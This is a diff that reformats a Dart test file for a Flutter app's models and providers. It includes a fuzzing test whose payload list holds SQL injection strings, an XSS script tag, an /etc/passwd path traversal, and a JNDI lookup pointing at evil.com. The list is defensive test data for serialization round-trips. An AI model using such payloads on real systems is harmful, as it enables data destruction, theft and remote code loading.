@@ -33,21 +33,20 @@ class FakeSettingsRepository extends Fake implements SettingsRepository {
   void dispose() {}
 }
 
-class FakeNotificationRepository extends Fake implements NotificationRepository {
+class FakeNotificationRepository extends Fake
+    implements NotificationRepository {
   @override
   Stream<List<NotificationModel>> watchNotifications(
     String userId, {
     DateTime? before,
-  }) =>
-      const Stream.empty();
+  }) => const Stream.empty();
   @override
   Future<List<NotificationModel>> getNotifications(
     String userId, {
     int limit = 50,
     DateTime? before,
     bool forceRemote = false,
-  }) async =>
-      [];
+  }) async => [];
 }
 
 class ConcreteBaseProvider extends BaseProvider {}
@@ -109,20 +108,23 @@ void main() {
   });
 
   group('2. UserSettings & AI Settings Tests', () {
-    test('UserSettings default settings creation and sub-settings integrity', () {
-      final settings = sm.UserSettings.defaultSettings('user-test-settings');
-      expect(settings.userId, 'user-test-settings');
-      expect(settings.notifications.enabled, true);
-      expect(settings.privacy.profileVisibility, sm.ProfileVisibility.public);
-      expect(settings.ai.responseStyle, sm.ResponseStyle.balanced);
+    test(
+      'UserSettings default settings creation and sub-settings integrity',
+      () {
+        final settings = sm.UserSettings.defaultSettings('user-test-settings');
+        expect(settings.userId, 'user-test-settings');
+        expect(settings.notifications.enabled, true);
+        expect(settings.privacy.profileVisibility, sm.ProfileVisibility.public);
+        expect(settings.ai.responseStyle, sm.ResponseStyle.balanced);
 
-      final json = settings.toJson();
-      expect(json['user_id'], 'user-test-settings');
+        final json = settings.toJson();
+        expect(json['user_id'], 'user-test-settings');
 
-      final fromJson = sm.UserSettings.fromJson(json);
-      expect(fromJson.userId, 'user-test-settings');
-      expect(fromJson.notifications.enabled, true);
-    });
+        final fromJson = sm.UserSettings.fromJson(json);
+        expect(fromJson.userId, 'user-test-settings');
+        expect(fromJson.notifications.enabled, true);
+      },
+    );
 
     test('AiSettings response style enum values and string parsing', () {
       final ai = sm.AiSettings(responseStyle: sm.ResponseStyle.concise);
@@ -137,10 +139,19 @@ void main() {
     test('SubscriptionTier string mapping and database representation', () {
       expect(SubscriptionTier.fromString('free'), SubscriptionTier.free);
       expect(SubscriptionTier.fromString('pro'), SubscriptionTier.pro);
-      expect(SubscriptionTier.fromString('ultimate'), SubscriptionTier.ultimate);
+      expect(
+        SubscriptionTier.fromString('ultimate'),
+        SubscriptionTier.ultimate,
+      );
       expect(SubscriptionTier.fromString('elite'), SubscriptionTier.ultimate);
-      expect(SubscriptionTier.fromString('creator_vip'), SubscriptionTier.creatorVip);
-      expect(SubscriptionTier.fromString('unknown_tier'), SubscriptionTier.free);
+      expect(
+        SubscriptionTier.fromString('creator_vip'),
+        SubscriptionTier.creatorVip,
+      );
+      expect(
+        SubscriptionTier.fromString('unknown_tier'),
+        SubscriptionTier.free,
+      );
 
       expect(SubscriptionTier.free.dbValue, 'free');
       expect(SubscriptionTier.pro.dbValue, 'pro');
@@ -158,53 +169,59 @@ void main() {
   group('4. NotificationModel & Payload Parsing Tests', () {
     final now = DateTime.utc(2026, 11, 5, 14, 0);
 
-    test('NotificationModel extracts snake_case and camelCase payloads safely', () {
-      final model = NotificationModel.fromJson({
-        'id': 'notif-101',
-        'user_id': 'user-target',
-        'title': 'Goal Milestone Reached',
-        'body': 'You have completed 80% of your weekly targets!',
-        'notification_type': 'milestone',
-        'is_read': false,
-        'created_at': now.toIso8601String(),
-        'data': {
-          'task_id': 'task-999',
-          'sender_name': 'Nova System',
-        },
-      });
+    test(
+      'NotificationModel extracts snake_case and camelCase payloads safely',
+      () {
+        final model = NotificationModel.fromJson({
+          'id': 'notif-101',
+          'user_id': 'user-target',
+          'title': 'Goal Milestone Reached',
+          'body': 'You have completed 80% of your weekly targets!',
+          'notification_type': 'milestone',
+          'is_read': false,
+          'created_at': now.toIso8601String(),
+          'data': {'task_id': 'task-999', 'sender_name': 'Nova System'},
+        });
 
-      expect(model.id, 'notif-101');
-      expect(model.title, 'Goal Milestone Reached');
-      expect(model.isRead, false);
-      expect(model.payload['task_id'], 'task-999');
-      expect(model.payload['sender_name'], 'Nova System');
-    });
+        expect(model.id, 'notif-101');
+        expect(model.title, 'Goal Milestone Reached');
+        expect(model.isRead, false);
+        expect(model.payload['task_id'], 'task-999');
+        expect(model.payload['sender_name'], 'Nova System');
+      },
+    );
   });
 
   group('5. Media Utility & Bucket Configuration Tests', () {
-    test('MediaBucket resolutions enforce correct size limits and visibility', () {
-      expect(MediaBucket.userAvatars.bucketName, 'user-avatars');
-      expect(MediaBucket.userAvatars.isPublic, true);
-      expect(MediaBucket.userAvatars.maxSizeMB, 15);
+    test(
+      'MediaBucket resolutions enforce correct size limits and visibility',
+      () {
+        expect(MediaBucket.userAvatars.bucketName, 'user-avatars');
+        expect(MediaBucket.userAvatars.isPublic, true);
+        expect(MediaBucket.userAvatars.maxSizeMB, 15);
 
-      expect(MediaBucket.socialMedia.bucketName, 'social-media');
-      expect(MediaBucket.socialMedia.isPublic, false);
-      expect(MediaBucket.socialMedia.maxSizeMB, 100);
+        expect(MediaBucket.socialMedia.bucketName, 'social-media');
+        expect(MediaBucket.socialMedia.isPublic, false);
+        expect(MediaBucket.socialMedia.maxSizeMB, 100);
 
-      expect(MediaBucket.dailyTaskMedia.bucketName, 'daily-task-media');
-      expect(MediaBucket.dailyTaskMedia.isPublic, false);
-    });
+        expect(MediaBucket.dailyTaskMedia.bucketName, 'daily-task-media');
+        expect(MediaBucket.dailyTaskMedia.isPublic, false);
+      },
+    );
   });
 
   group('6. TokenManagerService Tests', () {
-    test('TokenManagerService quota sanity and singleton initialization', () async {
-      final tokenManager = TokenManagerService();
-      await tokenManager.initialize();
-      expect(tokenManager.isInitialized, true);
+    test(
+      'TokenManagerService quota sanity and singleton initialization',
+      () async {
+        final tokenManager = TokenManagerService();
+        await tokenManager.initialize();
+        expect(tokenManager.isInitialized, true);
 
-      final canUse = await tokenManager.canUseTokens('test-user-1', 500);
-      expect(canUse, true);
-    });
+        final canUse = await tokenManager.canUseTokens('test-user-1', 500);
+        expect(canUse, true);
+      },
+    );
   });
 
   group('7. Provider Lifecycle Hardening & Post-Dispose Resilience', () {
@@ -244,84 +261,100 @@ void main() {
       expect(() => service.notifyListeners(), returnsNormally);
     });
 
-    test('DrawingOverlayController safely no-ops notifyListeners after dispose', () {
-      final controller = DrawingOverlayController();
-      controller.dispose();
-      expect(() => controller.notifyListeners(), returnsNormally);
-    });
+    test(
+      'DrawingOverlayController safely no-ops notifyListeners after dispose',
+      () {
+        final controller = DrawingOverlayController();
+        controller.dispose();
+        expect(() => controller.notifyListeners(), returnsNormally);
+      },
+    );
 
-    test('NotificationProvider safely no-ops notifyListeners after dispose', () {
-      final provider = NotificationProvider(repository: FakeNotificationRepository());
-      provider.dispose();
-      expect(() => provider.notifyListeners(), returnsNormally);
-    });
+    test(
+      'NotificationProvider safely no-ops notifyListeners after dispose',
+      () {
+        final provider = NotificationProvider(
+          repository: FakeNotificationRepository(),
+        );
+        provider.dispose();
+        expect(() => provider.notifyListeners(), returnsNormally);
+      },
+    );
   });
 
   group('8. Multi-User Security Simulation (40 Accounts) & IDOR Isolation', () {
-    test('40 Simulated distinct accounts profile isolation and identity boundaries', () {
-      final profiles = List.generate(40, (index) {
-        final userId = 'acc_user_${index.toString().padLeft(2, '0')}';
-        return UserProfile(
-          id: 'prof_$index',
-          userId: userId,
-          email: 'user_$index@example.org',
-          username: 'user_handle_$index',
-          displayName: 'Test User $index',
-          subscriptionTier: index % 5 == 0 ? 'pro' : (index % 3 == 0 ? 'ultimate' : 'free'),
-          isProfilePublic: index % 4 != 0,
-          openToChat: index % 2 == 0,
-          createdAt: DateTime.utc(2026, 1, 1),
-          updatedAt: DateTime.utc(2026, 1, 1),
-        );
-      });
+    test(
+      '40 Simulated distinct accounts profile isolation and identity boundaries',
+      () {
+        final profiles = List.generate(40, (index) {
+          final userId = 'acc_user_${index.toString().padLeft(2, '0')}';
+          return UserProfile(
+            id: 'prof_$index',
+            userId: userId,
+            email: 'user_$index@example.org',
+            username: 'user_handle_$index',
+            displayName: 'Test User $index',
+            subscriptionTier: index % 5 == 0
+                ? 'pro'
+                : (index % 3 == 0 ? 'ultimate' : 'free'),
+            isProfilePublic: index % 4 != 0,
+            openToChat: index % 2 == 0,
+            createdAt: DateTime.utc(2026, 1, 1),
+            updatedAt: DateTime.utc(2026, 1, 1),
+          );
+        });
 
-      expect(profiles.length, 40);
+        expect(profiles.length, 40);
 
-      // Verify each account is strictly isolated
-      for (int i = 0; i < profiles.length; i++) {
-        final current = profiles[i];
-        for (int j = 0; j < profiles.length; j++) {
-          if (i != j) {
-            final other = profiles[j];
-            expect(current.userId != other.userId, true);
-            expect(current.username != other.username, true);
-            expect(current.email != other.email, true);
+        // Verify each account is strictly isolated
+        for (int i = 0; i < profiles.length; i++) {
+          final current = profiles[i];
+          for (int j = 0; j < profiles.length; j++) {
+            if (i != j) {
+              final other = profiles[j];
+              expect(current.userId != other.userId, true);
+              expect(current.username != other.username, true);
+              expect(current.email != other.email, true);
+            }
           }
         }
-      }
-    });
+      },
+    );
 
-    test('SQL Injection and XSS Payload Fuzzing in Profile and Settings Models', () {
-      const maliciousPayloads = [
-        "'; DROP TABLE user_profiles; --",
-        "<script>alert('XSS-INJECTION')</script>",
-        "admin' OR '1'='1",
-        "\" UNION SELECT * FROM user_settings --",
-        "../../etc/passwd",
-        "\${jndi:ldap://evil.com/a}",
-      ];
+    test(
+      'SQL Injection and XSS Payload Fuzzing in Profile and Settings Models',
+      () {
+        const maliciousPayloads = [
+          "'; DROP TABLE user_profiles; --",
+          "<script>alert('XSS-INJECTION')</script>",
+          "admin' OR '1'='1",
+          "\" UNION SELECT * FROM user_settings --",
+          "../../etc/passwd",
+          "\${jndi:ldap://evil.com/a}",
+        ];
 
-      for (final payload in maliciousPayloads) {
-        final profile = UserProfile(
-          id: 'prof-fuzz',
-          userId: 'user-fuzz',
-          email: 'fuzz@example.com',
-          username: 'safe_fuzz',
-          displayName: payload,
-          about: payload,
-          address: payload,
-          createdAt: DateTime.now(),
-          updatedAt: DateTime.now(),
-        );
+        for (final payload in maliciousPayloads) {
+          final profile = UserProfile(
+            id: 'prof-fuzz',
+            userId: 'user-fuzz',
+            email: 'fuzz@example.com',
+            username: 'safe_fuzz',
+            displayName: payload,
+            about: payload,
+            address: payload,
+            createdAt: DateTime.now(),
+            updatedAt: DateTime.now(),
+          );
 
-        final json = profile.toRemoteJson();
-        expect(json['display_name'], payload);
-        expect(json['about'], payload);
+          final json = profile.toRemoteJson();
+          expect(json['display_name'], payload);
+          expect(json['about'], payload);
 
-        final deserialized = UserProfile.fromJson(json);
-        expect(deserialized.displayName, payload);
-        expect(deserialized.about, payload);
-      }
-    });
+          final deserialized = UserProfile.fromJson(json);
+          expect(deserialized.displayName, payload);
+          expect(deserialized.about, payload);
+        }
+      },
+    );
   });
 }
